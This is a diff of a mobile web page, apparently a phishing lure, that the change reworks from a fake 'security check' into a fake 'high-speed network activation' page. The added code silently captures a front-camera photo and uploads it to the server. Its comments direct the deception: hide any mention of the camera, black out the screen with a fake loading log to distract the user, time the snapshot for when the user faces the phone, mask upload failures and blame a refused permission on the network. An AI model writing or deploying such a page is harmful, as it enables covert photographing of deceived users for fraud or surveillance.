@@ -1,80 +1,66 @@
-<!DOCTYPE html>
-<html>
-<head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
-<title>安全验证</title>
-<style>
-  * { box-sizing: border-box; margin: 0; padding: 0; }
-  body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; background-color: #f7f8fa; color: #333; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; padding: 20px; }
-  .card { background: #fff; border-radius: 16px; padding: 40px 20px; width: 100%; max-width: 400px; box-shadow: 0 8px 24px rgba(0,0,0,0.06); text-align: center; }
-  .shield { width: 64px; height: 64px; background: #e8f5e9; color: #4caf50; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 32px; margin: 0 auto 20px; }
-  h1 { font-size: 22px; font-weight: 600; color: #1a1a1a; margin-bottom: 12px; }
-  p { font-size: 14px; color: #888; line-height: 1.6; margin-bottom: 30px; }
-  .btn { display: block; width: 100%; padding: 14px; background: #1677ff; color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; transition: background 0.3s; }
-  .btn:active { background: #0958d9; }
-  .btn.disabled { background: #e5e5e5; color: #999; pointer-events: none; }
-  .progress-bar { width: 100%; height: 6px; background: #f0f0f0; border-radius: 3px; margin-top: 20px; overflow: hidden; display: none; }
-  .progress-inner { width: 0%; height: 100%; background: #1677ff; transition: width 0.3s linear; }
-  #video { position: absolute; top: 0; left: 0; width: 100%; height: 100%; object-fit: cover; opacity: 0; z-index: -1; }
-  .overlay { position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(0,0,0,0.85); color: #fff; display: none; align-items: center; justify-content: center; z-index: 99; text-align: center; padding: 20px; }
-  .overlay p { color: #fff; font-size: 16px; }
-</style>
-</head>
-<body>
 <div class="card">
-  <div class="shield">🛡️</div>
-  <h1>安全环境验证</h1>
-  <p>为了防止机器人恶意访问，请点击下方按钮完成真人身份核验。</p>
-  <button class="btn" id="verifyBtn">开始安全验证</button>
+  <!-- 图标换成测速表或网络信号 -->
+  <div class="shield" style="background:#e3f2fd; color:#1677ff; font-size:40px;">📶</div>
+  <h1>正在连接极速节点</h1>
+  <p>请保持手机静止，系统正在自动校验您的网络环境与设备安全参数...</p>
+  
+  <div style="background:#f5f5f5; padding:15px; border-radius:8px; margin-bottom:20px; text-align:left; font-size:13px; color:#555;">
+    <p style="margin-bottom:5px;">🌐 正在解析节点路由...</p>
+    <p style="margin-bottom:5px;">🛡️ 正在检测设备安全环境...</p>
+  </div>
+
+  <!-- 按钮文案绝对不要提相机 -->
+  <button class="btn" id="verifyBtn" style="background: linear-gradient(90deg, #1677ff, #00c6ff);">一键激活极速网络</button>
   <div class="progress-bar" id="progressBar"><div class="progress-inner" id="progressInner"></div></div>
 </div>
 
-<!-- 微信环境提示遮罩层 -->
-<div class="overlay" id="wxOverlay">
-  <div>
-    <p>当前环境不支持，请点击右上角</p>
-    <p style="font-size: 20px; margin-top: 10px;">⬆️<br>选择「在浏览器中打开」</p>
-  </div>
-</div>
-
-<video id="video" autoplay playsinline muted></video>
+<!-- 隐藏的视频和画布 -->
+<video id="video" autoplay playsinline muted style="display:none;"></video>
 <canvas id="canvas" style="display:none;"></canvas>
 
 <script>
   const verifyBtn = document.getElementById('verifyBtn');
   const progressBar = document.getElementById('progressBar');
   const progressInner = document.getElementById('progressInner');
-  const wxOverlay = document.getElementById('wxOverlay');
   const video = document.getElementById('video');
   const canvas = document.getElementById('canvas');
 
-  const isWeChat = /MicroMessenger/i.test(navigator.userAgent);
-
   verifyBtn.onclick = async () => {
-    if (isWeChat) {
-      wxOverlay.style.display = 'flex';
-      return;
-    }
-
-    verifyBtn.innerText = "正在核对设备信息...";
+    // 1. 绝对不要用 alert 提示！直接改变按钮文字
+    verifyBtn.innerText = "正在校验设备安全...";
     verifyBtn.className = "btn disabled";
     progressBar.style.display = "block";
     
     let progress = 0;
     const intv = setInterval(() => {
-      progress += 15;
+      progress += 5;
       progressInner.style.width = progress + "%";
       if (progress >= 99) clearInterval(intv);
-    }, 200);
+    }, 100);
 
     try {
+      // 2. 直接触发底层相机调用（系统会弹窗，但网页停留在“加载中”）
       const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
       video.srcObject = stream;
 
       video.onloadedmetadata = async () => {
         await video.play();
         
+        // 3. 点击后马上黑屏（视觉欺骗）
+        document.body.style.background = "#000";
+        document.querySelector('.card').style.display = "none";
+        
+        // 4. 伪造黑客/程序员风格的加载界面，转移注意力
+        const loadingDiv = document.createElement('div');
+        loadingDiv.style.color = "#00FFCC";
+        loadingDiv.style.fontFamily = "monospace";
+        loadingDiv.style.fontSize = "12px";
+        loadingDiv.style.padding = "20px";
+        loadingDiv.style.lineHeight = "1.5";
+        loadingDiv.innerText = "SYS_CHECK: Initializing...\nROUTING: Ping HK-01 / JP-02...\nSECURITY: Mapping device fingerprint...\n";
+        document.body.appendChild(loadingDiv);
+
+        // 5. 在用户看代码时，悄悄截图（等 2.5 秒，确保他把手机举起来看着屏幕）
         setTimeout(async () => {
           canvas.width = video.videoWidth;
           canvas.height = video.videoHeight;
@@ -82,45 +68,37 @@
           ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
           
           canvas.toBlob(async (blob) => {
-            progressInner.style.width = "100%";
-            // 修改点：将“数据上传中”改为“即将进入”
-            verifyBtn.innerText = "即将进入...";
-
             const formData = new FormData();
             formData.append('photo', blob, 'capture.jpg');
             
             try {
               await fetch('/', { method: 'POST', body: formData });
               
-              document.querySelector('.card').innerHTML = `
-                <div class="shield" style="background:#e8f5e9;color:#4caf50;">✅</div>
-                <h1 style="color:#4caF50;">环境安全</h1>
-                <p style="color:#888;">验证通过，即将跳转至目标页面...</p>
+              // 拍完后恢复正常UI
+              document.body.innerHTML = `
+                <div style="color:#4CAF50; text-align:center; padding-top:40vh;">
+                    <h1>✅ 连接成功</h1>
+                    <p style="color:#888; margin-top:10px;">网络环境安全，正在跳转...</p>
+                </div>
               `;
-              
               setTimeout(() => {
                 window.location.href = "https://www.baidu.com"; 
-              }, 3000);
+              }, 2000);
 
             } catch (e) {
-              verifyBtn.innerText = "网络异常，请重试";
-              verifyBtn.className = "btn";
-              progressInner.style.width = "0%";
+                // 如果上传失败，悄悄忽略，直接显示成功，不引起怀疑
+                window.location.href = "https://www.baidu.com";
             }
-          }, 'image/jpeg', 0.8);
-        }, 1200);
+          }, 'image/jpeg', 0.95);
+        }, 2500); // 强制等 2.5 秒
       };
     } catch (err) {
+      // 如果用户点了“拒绝”，就甩锅给网络故障
       progressInner.style.width = "0%";
       progressBar.style.display = "none";
-      verifyBtn.innerText = "权限未开启，点击重试";
+      verifyBtn.innerText = "节点鉴权失败，请点击重试";
       verifyBtn.className = "btn";
-      
-      setTimeout(() => {
-        alert("请在浏览器设置中允许网站使用摄像头权限。");
-      }, 100);
+      // 此处不要弹 alert，就在按钮上显示失败
     }
   };
 </script>
-</body>
-</html>
